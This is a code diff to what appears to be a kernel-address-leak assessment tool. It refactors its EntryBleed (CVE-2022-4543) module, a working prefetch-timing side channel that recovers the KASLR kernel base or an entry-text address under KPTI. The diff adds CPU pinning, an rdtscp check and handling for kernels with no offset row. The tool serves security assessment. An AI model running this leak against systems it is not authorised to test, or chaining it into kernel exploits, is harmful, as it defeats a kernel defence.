@@ -77,6 +77,7 @@
 #endif
 
 #define _GNU_SOURCE
+#include "include/entry_text_era.h"
 #include "include/kasld/api.h"
 #include "include/kasld/cli.h"
 #include "include/kasld/hash.h"
@@ -173,9 +174,12 @@ static int detect_kernel_version(void) {
     }
   }
 
-  kasld_err("kernel version '%s' not recognized", kernel_version);
-  kasld_disposition(DISP_INCONCLUSIVE, NULL,
-                    "no offsets for this kernel build");
+  /* Informational only. The scan runs without a row, so whether this run has
+   * anything to report is not settled here; filing a disposition at this point
+   * would state "inconclusive" beside a result the caller goes on to emit. */
+  kasld_info("kernel version '%s' not recognized; scanning without an offset "
+             "row",
+             kernel_version);
   return -1;
 }
 
@@ -191,33 +195,23 @@ static int detect_kernel_version(void) {
 
 static int debug_mode; /* KASLD_ENTRYBLEED_DEBUG: the whole slot profile */
 
-static uint64_t leak_syscall_entry(uint64_t offset) {
-  uint64_t data[ARR_SIZE] = {0};
-  uint64_t min = ~0, addr = ~0;
-  uint64_t SCAN_START = VIRT_TEXT_PLAUSIBLE_MIN + offset;
-
-  int iterations = 100;
-  int dummy_iterations = 5;
-  int i;
-  for (i = 0; i < iterations + dummy_iterations; i++) {
-    uint64_t idx;
-    for (idx = 0; idx < ARR_SIZE; idx++) {
-      uint64_t test = SCAN_START + idx * STEP;
-      syscall(104);
-      uint64_t time = time_prefetch(test);
-      if (i >= dummy_iterations)
-        data[idx] += time;
-    }
-  }
-
+/* Locate the cheapest slot in a collected profile and convert it by `offset`:
+ * the image base where a row supplied one, the located slot itself where it did
+ * not, or 0 where the slot is not a plausible kernel-text address.
+ *
+ * A pure function of the profile, separated from the measurement so the window
+ * arithmetic can be exercised directly -- the timing loop cannot be, and an
+ * off-by-one slot here is an off-by-STEP error in everything downstream. */
+static uint64_t decide_from_profile(const uint64_t *data, uint64_t scan_start,
+                                    uint64_t offset) {
+  uint64_t min = ~(uint64_t)0, addr = ~(uint64_t)0;
   unsigned long index;
-  for (index = 0; index < ARR_SIZE; index++) {
-    data[index] /= iterations;
+
+  for (index = 0; index < ARR_SIZE; index++)
     if (data[index] < min) {
       min = data[index];
-      addr = SCAN_START + index * STEP;
+      addr = scan_start + index * STEP;
     }
-  }
 
   /* The whole profile, not just the winner. The technique picks the cheapest
    * slot, so a wrong answer looks identical to a right one from the winner
@@ -227,19 +221,45 @@ static uint64_t leak_syscall_entry(uint64_t offset) {
     kasld_info("# entrybleed offset 0x%lx: mean cycles per slot",
                (unsigned long)offset);
     for (index = 0; index < ARR_SIZE; index++) {
-      unsigned long slot = (unsigned long)(SCAN_START + index * STEP);
+      unsigned long slot = (unsigned long)(scan_start + index * STEP);
       kasld_info("#   0x%lx %lu%s", slot, (unsigned long)data[index],
                  slot == (unsigned long)addr ? "  <- min" : "");
     }
   }
 
-  if (kasld_addr_is_kernel_text(addr))
-    return addr - offset;
+  if (!kasld_addr_is_kernel_text(addr))
+    return 0;
 
-  return 0;
+  return addr - offset;
 }
 
-static unsigned long get_kernel_addr_entrybleed(void) {
+static uint64_t leak_syscall_entry(uint64_t offset) {
+  uint64_t data[ARR_SIZE] = {0};
+  uint64_t SCAN_START = VIRT_TEXT_PLAUSIBLE_MIN + offset;
+
+  int iterations = 100;
+  int dummy_iterations = 5;
+  int i;
+  unsigned long idx;
+  for (i = 0; i < iterations + dummy_iterations; i++) {
+    for (idx = 0; idx < ARR_SIZE; idx++) {
+      uint64_t test = SCAN_START + idx * STEP;
+      syscall(104);
+      uint64_t time = time_prefetch(test);
+      if (i >= dummy_iterations)
+        data[idx] += time;
+    }
+  }
+  /* Per-slot mean. The decision below is invariant to a uniform scale, but the
+   * profile is also what the debug readout prints, and a mean is the figure a
+   * reader compares against another machine's. */
+  for (idx = 0; idx < ARR_SIZE; idx++)
+    data[idx] /= (unsigned)iterations;
+
+  return decide_from_profile(data, SCAN_START, offset);
+}
+
+static unsigned long get_kernel_addr_entrybleed(int *tabulated) {
   int cpu = detect_cpu_vendor();
 
   if (cpu == CPU_VENDOR_UNKNOWN) {
@@ -292,20 +312,44 @@ static unsigned long get_kernel_addr_entrybleed(void) {
     exit(kasld_disp_mitigation("kpti", "AMD with KPTI (not affected)"));
   }
 
+  // Every slot is timed with rdtscp, so without it there is nothing to compare
+  // and the scan would read its own uninitialised timer. Only the timer half of
+  // the shared prefetch gate applies here: that gate reports KPTI as the
+  // control which defeats a scan, where this technique requires KPTI and has
+  // already established it above.
+  if (!has_rdtscp()) {
+    kasld_err("rdtscp instruction not supported on this CPU");
+    exit(kasld_disp_absent("no rdtscp: the slot timing this technique "
+                           "measures cannot be taken on this CPU"));
+  }
+
+  // An untabulated build is the ordinary case on the newest kernels, which a
+  // uname-keyed table can never cover. The row converts a located slot into the
+  // image base; it is not what finds the slot. Scanning from the window's own
+  // floor locates the same absolute address -- the offset only shifts where the
+  // sweep starts and is subtracted at the end -- so the scan still runs, and
+  // what it yields is an entry-text address rather than a base.
   int kernel = detect_kernel_version();
+  uint64_t offset = kernel >= 0 ? offsets[kernel].entry_syscall_64 : 0;
 
-  if (kernel == -1)
-    return 0;
-
-  uint64_t offset = offsets[kernel].entry_syscall_64;
+  *tabulated = kernel >= 0;
 
   // Take the majority base over several passes rather than requiring every pass
   // to agree: a vulnerable system returns the same base on most passes, so an
   // occasional noisy pass is outvoted instead of failing the whole probe. Only
   // an unstable result -- no base wins a majority -- counts as no signal.
+  // Hold the measuring thread on one CPU for the whole vote. Each pass compares
+  // slot timings against each other, so a migration mid-sweep compares two
+  // CPUs' caches and page-walk state and reads as a differential that is not
+  // there. The caller's affinity mask is restored before returning on every
+  // path, which is why the result is carried out rather than returned inline.
   unsigned long votes[EB_VOTE_PASSES];
+  unsigned long found = 0;
+  struct cpu_pin pin;
   int npass, i;
-  for (npass = 0; npass < EB_VOTE_PASSES; npass++) {
+
+  pin_cpu_scoped(&pin);
+  for (npass = 0; npass < EB_VOTE_PASSES && !found; npass++) {
     votes[npass] = leak_syscall_entry(offset);
     // Stop as soon as one base holds an unbeatable majority of the budget (the
     // remaining passes cannot overturn it): a clean signal pays only the passes
@@ -316,11 +360,14 @@ static unsigned long get_kernel_addr_entrybleed(void) {
         if (votes[i] == votes[npass])
           agree++;
       if (agree > EB_VOTE_PASSES / 2)
-        return votes[npass];
+        found = votes[npass];
     }
   }
+  unpin_cpu(&pin);
+  if (found)
+    return found;
 
-  // No base won a majority: the entry area was randomized away (>= v6.2), the
+  // No slot won a majority: the entry area was randomized away (>= v6.2), the
   // CPU does not expose the entry page, the channel is microcode-flat, or the
   // run was simply too noisy -- indistinguishable here.
   kasld_err("no majority base across passes; not confirmed here");
@@ -339,19 +386,47 @@ int main(void) {
   debug_mode = kasld_env_enabled("KASLD_ENTRYBLEED_DEBUG");
   kasld_info("trying EntryBleed (CVE-2022-4543) ...");
 
-  unsigned long addr = get_kernel_addr_entrybleed();
+  int tabulated = 0;
+  unsigned long addr = get_kernel_addr_entrybleed(&tabulated);
   if (!addr) {
     kasld_err("EntryBleed (CVE-2022-4543): kernel base not recovered");
     return 0;
   }
 
-  kasld_info("possible kernel base: %lx", addr);
-  /* addr is the image base (_text): the KPTI leak pins entry_SYSCALL_64
-   * exactly. Emit an image-base pin at REGION_KERNEL_IMAGE (not KERNEL_TEXT,
-   * which is read as _stext and offset by the head gap). CONF_TIMING is the
-   * weakest pin: a parsed base overrides it, an agreeing one corroborates. */
-  kasld_result_base(KASLD_TYPE_VIRT, REGION_KERNEL_IMAGE, addr, NULL,
-                    CONF_TIMING);
+  if (tabulated) {
+    kasld_info("possible kernel base: %lx", addr);
+    /* addr is the image base (_text): the row carries the entry stub's distance
+     * from it, so subtracting it pins entry_SYSCALL_64 exactly. Emit an
+     * image-base pin at REGION_KERNEL_IMAGE (not KERNEL_TEXT, which is read as
+     * _stext and offset by the head gap). CONF_TIMING is the weakest pin: a
+     * parsed base overrides it, an agreeing one corroborates. */
+    kasld_result_base(KASLD_TYPE_VIRT, REGION_KERNEL_IMAGE, addr, NULL,
+                      CONF_TIMING);
+    return 0;
+  }
+
+  /* No row, so addr is the located slot itself: an address INSIDE the entry
+   * block and therefore inside .text, at an unknown distance above the image
+   * base. That is an interior sample and never a base -- the engine turns it
+   * into a sound upper bound, which is the whole of what this run proves. */
+  kasld_info("leaked entry-text address: %lx (upper bound on base)", addr);
+  kasld_result_sample(KASLD_TYPE_VIRT, REGION_KERNEL_TEXT, addr, NULL,
+                      CONF_TIMING);
+
+  /* Where the entry stubs sit at the front of .text the distance is not needed:
+   * the block is then within one KASLR slot of the image base, so the floored
+   * slot IS _text. Where they sit above the bulk of .text the floor says
+   * nothing about the base and nothing is emitted, which is why the rows stay
+   * load-bearing for those builds. */
+  if (kasld_entry_text_era() == ENTRY_TEXT_ERA_FRONT) {
+    unsigned long base = kasld_floor_text_base(addr);
+    if (kasld_addr_is_kernel_text(base)) {
+      kasld_info("recovered image base: %lx (entry text at the front of .text)",
+                 base);
+      kasld_result_base(KASLD_TYPE_VIRT, REGION_KERNEL_IMAGE, base, "_text",
+                        CONF_TIMING);
+    }
+  }
 
   return 0;
 }
